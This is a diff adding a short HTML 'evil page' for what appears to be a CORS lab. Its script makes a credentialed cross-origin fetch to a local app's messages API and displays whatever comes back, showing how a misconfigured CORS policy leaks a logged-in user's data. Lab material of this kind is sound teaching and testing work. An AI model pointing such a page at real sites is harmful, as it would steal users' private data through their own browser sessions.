@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>CORS Lab — Evil Page</title>
+</head>
+<body>
+    <h1>CORS Lab — Evil Page</h1>
+    <pre id="out">Loading...</pre>
+    <script>
+        fetch('http://app.localhost:5000/api/messages', { credentials: 'include' })
+            .then(r => r.text())
+            .then(data => {
+                document.getElementById('out').textContent = data;
+            })
+            .catch(e => {
+                document.getElementById('out').textContent = 'CORS blocked: ' + e;
+            });
+    </script>
+</body>
+</html>
